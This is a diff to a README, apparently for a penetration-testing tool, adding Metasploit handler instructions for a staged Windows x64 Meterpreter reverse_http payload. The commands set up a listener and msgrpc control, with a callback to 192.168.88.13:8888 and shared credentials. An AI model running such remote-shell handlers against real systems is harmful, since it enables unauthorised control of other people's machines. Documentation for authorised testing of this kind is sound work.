@@ -68,7 +68,10 @@ its own framework's `metasploit-payloads` binaries.
 ## Metasploit setup
 
 The handler and the `msgrpc` plugin must run in the same msfconsole process so
-`session.list` sees the handler's sessions:
+`session.list` sees the handler's sessions. Use the handler payload matching the
+config you are running.
+
+For `config.json` (stageless):
 
 ```text
 use exploit/multi/handler
@@ -79,6 +82,22 @@ set ExitOnSession false
 run -j
 load msgrpc User=msf Pass=mutagen ServerHost=127.0.0.1 ServerPort=55552
 ```
+
+For `config_staged.json` (staged), set the staged payload name instead:
+
+```text
+use exploit/multi/handler
+set PAYLOAD windows/x64/meterpreter/reverse_http
+set LHOST 0.0.0.0
+set LPORT 8888
+set ExitOnSession false
+run -j
+load msgrpc User=msf Pass=mutagen ServerHost=127.0.0.1 ServerPort=55552
+```
+
+Both example configs use `192.168.88.13:8888` and `msgrpc` on
+`127.0.0.1:55552`, and expect the same `msf`/`mutagen` credentials. Run only one
+handler on port 8888 at a time (or use a different `LPORT` for each config).
 
 The config's callback credentials match `load msgrpc User=msf Pass=mutagen ...`.
 If a handler is already running, just run the `load msgrpc ...` line in that
